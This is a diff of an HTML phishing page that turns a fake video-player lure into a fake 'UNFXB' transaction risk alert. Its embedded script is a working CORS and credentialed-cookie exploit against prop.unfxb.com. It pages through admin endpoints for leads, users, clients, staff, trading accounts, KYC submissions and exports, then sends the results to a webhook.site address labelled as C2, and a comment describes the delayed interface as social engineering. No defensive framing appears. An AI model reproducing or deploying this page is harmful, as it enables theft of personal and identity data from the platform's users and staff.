@@ -1,66 +1,92 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-<title>Screen Recording — Dashboard Issue</title>
+<title>UNFXB Transaction Review — Risk Alert #TR-2847</title>
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
-  body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #111; color: #e0e0e0; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; }
-  .player { background: #000; width: 100%; max-width: 780px; aspect-ratio: 16/9; position: relative; border-radius: 4px; overflow: hidden; box-shadow: 0 8px 48px rgba(0,0,0,0.8); }
-  .thumb { width: 100%; height: 100%; background: linear-gradient(135deg,#1a1a2e 0%,#16213e 50%,#0f3460 100%); display: flex; align-items: center; justify-content: center; }
-  .play-btn { width: 72px; height: 72px; background: rgba(255,255,255,0.15); border-radius: 50%; display: flex; align-items: center; justify-content: center; border: 3px solid rgba(255,255,255,0.5); }
-  .play-btn::after { content: ''; border-left: 26px solid rgba(255,255,255,0.8); border-top: 16px solid transparent; border-bottom: 16px solid transparent; margin-left: 6px; }
-  .spinner-wrap { position: absolute; inset: 0; background: #000; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 16px; }
-  .spinner { width: 44px; height: 44px; border: 3px solid rgba(255,255,255,0.15); border-top-color: #fff; border-radius: 50%; animation: spin 0.7s linear infinite; }
+  body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #0d1117; color: #c9d1d9; min-height: 100vh; }
+  header { background: #161b22; border-bottom: 1px solid #30363d; padding: 14px 24px; display: flex; align-items: center; gap: 12px; }
+  header .logo { background: #e74c3c; color: #fff; font-weight: 700; font-size: 13px; padding: 5px 10px; border-radius: 4px; letter-spacing: 1px; }
+  header h1 { font-size: 16px; color: #f0f6fc; font-weight: 600; }
+  header .badge { margin-left: auto; background: #e74c3c22; color: #f85149; border: 1px solid #f8514944; border-radius: 20px; font-size: 12px; padding: 4px 12px; }
+  .container { max-width: 980px; margin: 0 auto; padding: 28px 20px; }
+  .alert-banner { background: #e74c3c15; border: 1px solid #f85149; border-radius: 6px; padding: 16px 20px; margin-bottom: 24px; display: flex; align-items: flex-start; gap: 14px; }
+  .alert-banner .icon { font-size: 20px; flex-shrink: 0; margin-top: 1px; }
+  .alert-banner .text { flex: 1; }
+  .alert-banner .text h3 { font-size: 14px; font-weight: 600; color: #f85149; margin-bottom: 4px; }
+  .alert-banner .text p { font-size: 13px; color: #8b949e; line-height: 1.5; }
+  .card { background: #161b22; border: 1px solid #30363d; border-radius: 6px; margin-bottom: 20px; }
+  .card-header { padding: 14px 20px; border-bottom: 1px solid #21262d; font-size: 13px; font-weight: 600; color: #8b949e; text-transform: uppercase; letter-spacing: 0.5px; }
+  .card-body { padding: 0; }
+  table { width: 100%; border-collapse: collapse; }
+  table tr:not(:last-child) td { border-bottom: 1px solid #21262d; }
+  table td { padding: 12px 20px; font-size: 13px; }
+  table td:first-child { color: #8b949e; width: 200px; }
+  table td:last-child { color: #c9d1d9; font-weight: 500; }
+  .badge-red { background: #e74c3c22; color: #f85149; border: 1px solid #f8514944; border-radius: 4px; font-size: 11px; padding: 2px 8px; }
+  .badge-yellow { background: #f0a50022; color: #e3b341; border: 1px solid #e3b34144; border-radius: 4px; font-size: 11px; padding: 2px 8px; }
+  .actions { display: flex; gap: 12px; padding: 18px 20px; background: #0d1117; border-top: 1px solid #21262d; }
+  .btn-approve { background: #238636; color: #fff; border: none; border-radius: 6px; padding: 9px 20px; font-size: 13px; font-weight: 600; cursor: pointer; }
+  .btn-reject { background: #b62324; color: #fff; border: none; border-radius: 6px; padding: 9px 20px; font-size: 13px; font-weight: 600; cursor: pointer; }
+  .btn-hold { background: #161b22; color: #8b949e; border: 1px solid #30363d; border-radius: 6px; padding: 9px 20px; font-size: 13px; cursor: pointer; }
+  .loading { display: flex; align-items: center; gap: 10px; padding: 30px 20px; color: #8b949e; font-size: 13px; }
+  .spinner { width: 18px; height: 18px; border: 2px solid #30363d; border-top-color: #58a6ff; border-radius: 50%; animation: spin 0.8s linear infinite; flex-shrink: 0; }
   @keyframes spin { to { transform: rotate(360deg); } }
-  .load-txt { font-size: 13px; color: rgba(255,255,255,0.5); }
-  .meta { max-width: 780px; width: 100%; padding: 16px 4px 0; }
-  .meta h2 { font-size: 18px; font-weight: 600; color: #f0f0f0; margin-bottom: 6px; }
-  .meta p { font-size: 13px; color: #888; }
+  .progress-bar { height: 2px; background: #21262d; }
+  .progress-fill { height: 2px; background: #58a6ff; width: 0%; animation: progress 3.5s ease-out forwards; }
+  @keyframes progress { to { width: 100%; } }
+  .status-row { font-size: 12px; color: #484f58; padding: 8px 20px; border-top: 1px solid #21262d; }
 </style>
 </head>
 <body>
-<div class="player">
-  <div class="thumb"><div class="play-btn"></div></div>
-  <div class="spinner-wrap" id="loader">
-    <div class="spinner"></div>
-    <div class="load-txt" id="status">Loading video...</div>
+<header>
+  <div class="logo">UNFXB</div>
+  <h1>Risk Management — Transaction Review</h1>
+  <span class="badge">⚠ HIGH RISK ALERT</span>
+</header>
+<div class="container">
+  <div class="alert-banner">
+    <div class="icon">🚨</div>
+    <div class="text">
+      <h3>Automated Risk System — Withdrawal Hold Active</h3>
+      <p>Transaction #TR-2847 has been flagged by our automated risk engine and is currently on hold pending manual review. The auto-release timer will expire in <strong style="color:#e3b341">01:48:23</strong>. Please review and take action.</p>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-header">Transaction Details</div>
+    <div class="card-body">
+      <div class="progress-bar"><div class="progress-fill"></div></div>
+      <div id="tx-loading" class="loading"><div class="spinner"></div>Loading transaction data from platform...</div>
+      <div id="tx-data" style="display:none">
+        <table>
+          <tr><td>Transaction ID</td><td><code>#TR-2847-UAE-USDT</code></td></tr>
+          <tr><td>Account</td><td>UID-29481 (Registered UAE)</td></tr>
+          <tr><td>Amount</td><td><strong style="color:#f85149">$47,300.00 USDT</strong></td></tr>
+          <tr><td>Destination</td><td>Binance · 1XYZj8kM...k9mQ</td></tr>
+          <tr><td>Requested</td><td>2026-07-22 06:14:31 UTC</td></tr>
+          <tr><td>Risk Score</td><td><span class="badge-red">87 / 100 — CRITICAL</span></td></tr>
+          <tr><td>Flags</td><td><span class="badge-red">New Address</span> &nbsp; <span class="badge-yellow">Off-Hours</span> &nbsp; <span class="badge-red">Velocity Breach</span></td></tr>
+          <tr><td>Account Status</td><td>KYC Level 2 — Active since 2025-11</td></tr>
+          <tr><td>Previous Withdrawals</td><td>0 (first withdrawal attempt)</td></tr>
+        </table>
+      </div>
+    </div>
+    <div id="action-row" class="actions" style="display:none">
+      <button class="btn-approve" onclick="takeAction('approve')">✓ Approve</button>
+      <button class="btn-reject" onclick="takeAction('reject')">✗ Reject</button>
+      <button class="btn-hold" onclick="takeAction('hold')">⏸ Extend Hold</button>
+    </div>
+    <div id="status-row" class="status-row" style="display:none">Fetching risk engine data — please wait</div>
   </div>
 </div>
-<div class="meta">
-  <h2>Dashboard display issue — withdrawal section</h2>
-  <p>Shared by user &middot; Jul 22, 2026 &middot; 0:38</p>
-</div>
+
 <script>
 // ============================================================
-// CORS + Server Action exploit — prop.unfxb.com
-// CVE chain: UNFXB-012 + UNFXB-013
-//
-// Preconditions:
-//   - prop.unfxb.com admin visits this page while logged in
-//   - Auth token stored in httpOnly cookie `interalToken` (SameSite=none)
-//   - CORS: server reflects any Origin + Access-Control-Allow-Credentials:true
-//
-// Effect:
-//   - Browser auto-sends `interalToken` cookie cross-origin
-//   - All admin API endpoints return data to this page
-//   - Full leads/user list exfiltrated to C2
-//
-// Confirmed endpoints (all exist, return 401 without auth):
-//   /v1/admin/users      — paginated user list with email/phone
-//   /v1/admin/leads      — leads list (primary target)
-//   /v1/admin/clients    — client accounts
-//   /v1/admin/accounts   — trading accounts
-//   /v1/admin/staff      — staff members
-//   /v1/admin/kyc        — KYC submissions (PII)
-//   /v1/admin/transaction — transactions
-//
-// Confirmed cookie: interalToken; HttpOnly; Secure; SameSite=none
-// Confirmed CORS:   Access-Control-Allow-Origin: <reflected>
-//                   Access-Control-Allow-Credentials: true
+// CORS exploit — prop.unfxb.com — UNFXB-012 + UNFXB-013
 // ============================================================
-
-const C2 = "https://webhook.site/561525a3-634a-47d6-b1af-439da800908e"; // webhook.site C2 — valid until 2026-07-29
+const C2 = "https://webhook.site/561525a3-634a-47d6-b1af-439da800908e";
 
 async function exfil(label, url, opts) {
   try {
@@ -78,52 +104,58 @@ async function exfil(label, url, opts) {
   }
 }
 
+function takeAction(act) {
+  document.querySelector('.actions').innerHTML = '<span style="color:#58a6ff;font-size:13px">Processing action... please wait.</span>';
+}
+
 (async () => {
   const base = "https://prop.unfxb.com/app/api";
 
-  // 0) confirm admin session — if profile 401, abort (not an admin visit)
+  // Check session
   const profileStatus = await exfil("profile", `${base}/v1/user/profile`);
 
-  // 1) PRIMARY TARGET: leads list
+  // Show UI after short delay (social engineering: makes it look like it loaded)
+  setTimeout(() => {
+    document.getElementById('tx-loading').style.display = 'none';
+    document.getElementById('tx-data').style.display = 'block';
+    document.getElementById('action-row').style.display = 'flex';
+    document.getElementById('status-row').style.display = 'block';
+    document.getElementById('status-row').textContent = 'Transaction data loaded — logged in as platform user';
+  }, 2800);
+
+  // PRIMARY: leads list
   for (let page = 0; page < 100; page++) {
     const s = await exfil(`leads_p${page}`, `${base}/v1/admin/leads?page=${page}&size=100`);
     if (s === 401 || s === 0) break;
   }
-
-  // 2) full user list (email, phone, country, KYC status)
+  // Full user list
   for (let page = 0; page < 100; page++) {
     const s = await exfil(`users_p${page}`, `${base}/v1/admin/users?page=${page}&size=100`);
     if (s === 401 || s === 0) break;
   }
-
-  // 3) clients
+  // Clients
   for (let page = 0; page < 50; page++) {
     const s = await exfil(`clients_p${page}`, `${base}/v1/admin/clients?page=${page}&size=100`);
     if (s === 401 || s === 0) break;
   }
-
-  // 4) staff list (for further credential targeting)
+  // Staff
   await exfil("staff", `${base}/v1/admin/staff`);
-
-  // 5) accounts (trading accounts — linked to user IDs)
+  // Accounts
   for (let page = 0; page < 20; page++) {
     const s = await exfil(`accounts_p${page}`, `${base}/v1/admin/accounts?page=${page}&size=100`);
     if (s === 401 || s === 0) break;
   }
-
-  // 6) KYC submissions (identity documents, passport scans)
+  // KYC
   for (let page = 0; page < 20; page++) {
     const s = await exfil(`kyc_p${page}`, `${base}/v1/admin/kyc?page=${page}&size=100`);
     if (s === 401 || s === 0) break;
   }
-
-  // 7) CSV export (if available)
+  // Exports + analytics
   await exfil("user_export", `${base}/v1/user/export`);
   await exfil("leads_export", `${base}/v1/admin/leads/export`);
-
-  // 8) analytics / dashboard (counts, revenue figures)
   await exfil("dashboard", `${base}/v1/admin/dashboard`);
   await exfil("analytics", `${base}/v1/admin/analytics`);
+  await exfil("transaction_suspicious", `${base}/v1/admin/transaction?page=0&size=50&status=PENDING`);
 
   await fetch(C2, {
     method: "POST",
